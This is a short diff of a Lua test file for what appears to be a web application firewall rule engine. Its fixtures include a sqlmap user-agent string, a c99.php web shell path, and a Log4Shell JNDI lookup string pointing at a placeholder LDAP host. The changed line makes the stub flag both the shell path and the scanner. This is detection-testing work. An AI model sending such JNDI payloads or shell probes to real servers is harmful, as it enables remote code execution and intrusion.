@@ -98,7 +98,7 @@ do
   local sqlmap = { ua = "sqlmap/1.8.2#stable (https://sqlmap.org)" }
   local shell  = { uri = "/wp-content/uploads/c99.php" }
   dofile("scripts/tests/waf_engine_stub.lua").says(function(e)
-    return e.uri == shell.uri and { { 413, "PATH", "c99.php" } }
+    return { e.uri == shell.uri and { 413, "PATH", "c99.php" } or e.headers["user-agent"] == sqlmap.ua and { 201, "UA_SQLMAP" } or nil }
   end)
   local log4j  = { args = "q=${jndi:ldap://198.51.100.9/a}" }
 
